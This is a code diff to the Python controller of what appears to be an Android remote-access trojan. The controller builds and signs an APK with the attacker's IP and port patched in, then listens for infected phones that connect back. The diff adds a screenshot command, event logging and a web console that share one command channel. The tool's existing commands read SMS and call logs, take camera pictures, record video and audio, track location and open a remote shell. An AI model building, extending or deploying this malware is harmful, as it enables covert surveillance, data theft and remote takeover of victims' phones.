@@ -15,6 +15,8 @@ import sys
 import threading
 import time
 
+from logger import EventLog, RuntimeState
+
 # ---------------------------------------------------------------------------
 # Protocol constants.
 #
@@ -80,6 +82,46 @@ def clearDirec():
 
 
 clear, direc = clearDirec()
+
+# ---------------------------------------------------------------------------
+# Logging / state / command bus (shared by the CLI and the web console)
+# ---------------------------------------------------------------------------
+
+LOG = None
+STATE = None
+COMMAND_QUEUE = queue.Queue()
+
+
+def get_log():
+    global LOG
+    if LOG is None:
+        LOG = EventLog()
+    return LOG
+
+
+def get_state():
+    global STATE
+    if STATE is None:
+        STATE = RuntimeState(get_log())
+    return STATE
+
+
+def _truncate(text, n=500):
+    text = str(text)
+    return text if len(text) <= n else text[:n] + " …(%d chars)" % len(text)
+
+
+def _log_device_message(msg):
+    """Route device output to the log with a sensible level."""
+    log = get_log()
+    lower = msg.lower()
+    if any(word in lower for word in ("error", "failed", "cant transfer", "doesnt exist",
+                                      "unknown command", "malformed", "not able", "unavailable")):
+        log.warn("device", _truncate(msg))
+    else:
+        log.info("device", _truncate(msg))
+    get_state().bump("messages")
+    get_state().update(last_activity=time.time())
 
 
 def ensure_dirs():
@@ -147,6 +189,7 @@ def help():
     deviceInfo                 --> returns basic info of the device
     camList                    --> returns cameraID
     takepic [cameraID]         --> Takes picture from camera
+    screenshot                 --> captures the screen (OS consent prompt on device)
     startVideo [cameraID]      --> starts recording the video
     stopVideo                  --> stop recording the video and return the video file
     startAudio                 --> starts recording the audio
@@ -446,8 +489,25 @@ def getImage(client):
     imageBuffer = client.read_payload().strip()
     if imageBuffer == "":
         print(stdOutput("error") + "Unable to connect to the Camera\n")
+        get_log().warn("device", "camera capture failed or was refused")
         return
-    _save_blob(filename, imageBuffer, "Image")
+    if _save_blob(filename, imageBuffer, "Image"):
+        get_log().info("session", "image saved to " + filename)
+
+
+def getScreenshot(client):
+    print(stdOutput("info") + "\033[0mCapturing Screen")
+    timestr = time.strftime("%Y%m%d-%H%M%S")
+    filename = "Dumps" + direc + "Screenshot_" + timestr + '.png'
+    data = client.read_payload().strip()
+    if data == "":
+        print(stdOutput("error") + "Unable to capture the screen "
+              "(consent prompt declined or capture unsupported)\n")
+        get_log().warn("device", "screen capture failed: empty payload "
+                       "(declined consent dialog, or Android < 5)")
+        return
+    if _save_blob(filename, data, "Screenshot"):
+        get_log().info("session", "screenshot saved to " + filename)
 
 
 def readSMS(client, data):
@@ -615,35 +675,71 @@ def callLogs(client):
 # ---------------------------------------------------------------------------
 
 def _dispatch(client, msg):
-    msg = msg.strip()
-    if msg == "IMAGE":
-        getImage(client)
-    elif msg.startswith("readSMS"):
-        content = msg.split(" ")
-        data = content[1] if len(content) > 1 else "unknown"
-        readSMS(client, data)
-    elif msg == "SHELL":
-        shell(client)
-    elif msg == "getLocation":
-        getLocation(client)
-    elif msg == "stopVideo123":
-        stopVideo(client)
-    elif msg == "stopAudio":
-        stopAudio(client)
-    elif msg == "callLogs":
-        callLogs(client)
-    elif msg == "help":
-        help()
-    else:
-        if "Unknown Command" in msg:
-            print(stdOutput("error") + msg)
-        elif "Hello there" in msg or msg.startswith(PROTOCOL_BANNER):
-            print("\033[1m" + msg)
+    msg_stripped = msg.strip()
+    _log_device_message(msg_stripped if len(msg_stripped) < 200 else msg_stripped[:200])
+    handlers = {
+        "IMAGE": getImage,
+        "SHELL": shell,
+        "getLocation": getLocation,
+        "stopVideo123": stopVideo,
+        "stopAudio": stopAudio,
+        "callLogs": callLogs,
+        "screenshot": getScreenshot,
+        "help": lambda c: help(),
+    }
+    try:
+        if msg_stripped in handlers:
+            handlers[msg_stripped](client)
+        elif msg_stripped.startswith("readSMS"):
+            content = msg_stripped.split(" ")
+            data = content[1] if len(content) > 1 else "unknown"
+            readSMS(client, data)
         else:
-            print(msg)
+            if "Unknown Command" in msg_stripped:
+                print(stdOutput("error") + msg)
+                get_log().warn("device", "device rejected an unknown command")
+            elif "Hello there" in msg_stripped or msg_stripped.startswith(PROTOCOL_BANNER):
+                print("\033[1m" + msg)
+            else:
+                print(msg)
+    except SessionLost:
+        raise
+    except Exception as e:
+        # one bad response must never kill the interpreter loop
+        get_log().exception("session", e)
+        print(stdOutput("error") + "handler failed: %s" % e)
+
+
+def _cli_feeder(q):
+    """Push CLI input into the command bus; exits cleanly without a TTY."""
+    while True:
+        try:
+            line = input()
+        except (EOFError, KeyboardInterrupt):
+            return
+        q.put(line)
+
+
+def _next_command():
+    """One interpreter command: CLI or web console, whichever comes first."""
+    prompt = "\033[1m\033[36mInterpreter:/> \033[0m"
+    print(prompt, end="", flush=True)
+    command = COMMAND_QUEUE.get()
+    return command
 
 
 def session_loop(client, initial_msg=None):
+    # whatever queued up while we were disconnected belongs to a dead session
+    dropped = 0
+    while True:
+        try:
+            COMMAND_QUEUE.get_nowait()
+            dropped += 1
+        except queue.Empty:
+            break
+    if dropped:
+        get_log().warn("session", "dropped %d stale command(s) queued before connect" % dropped)
+
     msg = initial_msg
     while True:
         if msg is None:
@@ -651,15 +747,19 @@ def session_loop(client, initial_msg=None):
                 msg = client.read_message()
             except SessionLost as e:
                 print(stdOutput("warning") + "Connection lost: %s" % e)
+                get_log().warn("session", "connection lost: %s" % e)
                 return
         _dispatch(client, msg)
         msg = None
-        message_to_send = input("\033[1m\033[36mInterpreter:/> \033[0m")
+        message_to_send = _next_command()
         if message_to_send.strip() == "exit":
             try:
                 client.send_command("exit")
             except SessionLost:
                 pass
+            get_state().bump("commands")
+            get_log().info("console", "command sent: 'exit'")
+            get_log().info("session", "operator closed the session (exit)")
             print(" ")
             print("\033[1m\033[32m\t (∗ ･‿･)ﾉ゛\033[0m")
             return
@@ -668,30 +768,59 @@ def session_loop(client, initial_msg=None):
                 client.send_command("clear")
             except SessionLost as e:
                 print(stdOutput("warning") + "Connection lost: %s" % e)
+                get_log().warn("session", "connection lost: %s" % e)
                 return
             clear()
             continue
         try:
             client.send_command(message_to_send)
+            get_log().info("console", "command sent: %r" % message_to_send.strip())
+            get_state().bump("commands")
+            get_state().update(last_activity=time.time())
         except SessionLost as e:
             print(stdOutput("warning") + "Connection lost: %s" % e)
+            get_log().warn("session", "connection lost: %s" % e)
             return
 
 
-def get_shell(ip, port):
+def get_shell(ip, port, web_port=8787, web_host="127.0.0.1", web_token=None):
     ensure_dirs()
+    log = get_log()
+    state = get_state()
     soc = socket.socket(type=socket.SOCK_STREAM)
     try:
         soc.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
         soc.bind((ip, int(port)))
     except Exception as e:
         print(stdOutput("error") + "\033[1m %s" % e)
+        log.exception("server", e)
         sys.exit(1)
 
     soc.listen(2)
+    listener = "%s:%s" % (ip, port)
+    state.update(listener=listener, started_at=time.time())
     print(banner)
-    print(stdOutput("info") + "Listening on \033[1m%s:%s\033[0m (plaintext, unauthenticated)"
-          % (ip, port))
+    print(stdOutput("info") + "Listening on \033[1m%s\033[0m (plaintext, unauthenticated)" % listener)
+    log.info("server", "listener up on " + listener)
+
+    if web_port:
+        try:
+            from dashboard import start_dashboard
+            console = start_dashboard(state, log, COMMAND_QUEUE,
+                                      dumps_dir=os.path.join(os.getcwd(), "Dumps"),
+                                      host=web_host, port=int(web_port), token=web_token)
+            url = "http://%s:%d" % (web_host, console.port)
+            if web_token:
+                url += "/?token=<web-token>"
+            print(stdOutput("info") + "Web console at \033[1m\033[36m%s\033[0m" % url)
+        except Exception as e:
+            log.exception("web", e)
+            print(stdOutput("warning") + "web console failed to start: %s" % e)
+
+    # CLI input shares the command bus with the web console
+    threading.Thread(target=_cli_feeder, args=(COMMAND_QUEUE,), daemon=True,
+                     name="cli-feeder").start()
+
     while True:
         que = queue.Queue()
         t = threading.Thread(target=connection_checker, args=[soc, que])
@@ -704,23 +833,34 @@ def get_shell(ip, port):
         if isinstance(result, Exception):
             print(" ")
             print(stdOutput("warning") + "Handshake failed: %s" % result)
+            log.warn("session", "handshake failed: %s" % result)
             continue
         session, addr, model = result
         clear()
-        print("\033[1m\033[33mGot connection from \033[31m" + "".join(str(addr))
+        peer = "".join(str(addr))
+        print("\033[1m\033[33mGot connection from \033[31m" + peer
               + "\033[0m  (protocol: " + session.mode + (", model: " + model if model else "") + ")")
         print(" ")
+        log.info("session", "device connected from %s (protocol %s%s)"
+                 % (peer, session.mode, (", model " + model) if model else ""))
+        state.update(connected=True, peer=peer, protocol=session.mode,
+                     model=model or "unknown", connected_at=time.time(),
+                     last_activity=time.time())
         initial = None
         if session.mode == Session.MODE_V2:
             initial = PROTOCOL_BANNER + (" " + model if model else "")
         try:
             session_loop(session, initial_msg=initial)
+        except Exception as e:
+            log.exception("session", e)
         finally:
             try:
                 session.sock.close()
             except OSError:
                 pass
+            state.update(connected=False, peer=None, connected_at=None)
         print(stdOutput("info") + "Session closed. Listening again (the device reconnects on its own)...")
+        log.info("session", "session closed; back to listening")
 
 
 def connection_checker(socket_, queue_):
@@ -803,6 +943,8 @@ def build(ip, port, output, icon=None):
         print(stdOutput("error") + "Output name must be a plain file name (letters, digits, . _ -)")
         sys.exit(1)
 
+    log = get_log()
+    log.info("build", "building APK for %s:%s -> %s" % (ip, port, output or "karma.apk"))
     editor = os.path.join("Compiled_apk", "smali", "com", "example", "reverseshell2", "config.smali")
     try:
         with open(editor, "r") as fh:
@@ -810,6 +952,7 @@ def build(ip, port, output, icon=None):
         patched = patch_config_smali(original, ip, str(port), bool(icon))
     except (OSError, ValueError) as e:
         print(stdOutput("error") + str(e))
+        log.exception("build", e)
         sys.exit(1)
 
     java_version = execute(["java", "-version"])
@@ -834,6 +977,7 @@ def build(ip, port, output, icon=None):
         if resOut.returncode:
             print("\r" + (resOut.stderr or resOut.stdout or "build failed"))
             print(stdOutput("error") + "Building Failed")
+            log.error("build", "apktool build failed", (resOut.stderr or resOut.stdout or "")[:1000])
             return False
         print(stdOutput("success") + "Successfully apk built in \033[1m\033[32m" + getpwd(outFileName) + "\033[0m")
         print(stdOutput("info") + "\033[0mSigning the apk")
@@ -849,8 +993,10 @@ def build(ip, port, output, icon=None):
         if resOut.returncode:
             print("\r" + (resOut.stderr or resOut.stdout or "signing failed"))
             print(stdOutput("error") + "Signing Failed")
+            log.error("build", "APK signing failed", (resOut.stderr or resOut.stdout or "")[:1000])
             return False
         print(stdOutput("success") + "Successfully signed the apk \033[1m\033[32m" + outFileName + "\033[0m")
+        log.info("build", "APK built and signed: " + outFileName)
         return True
     finally:
         # never leave the tracked smali tree dirty, whatever happened above
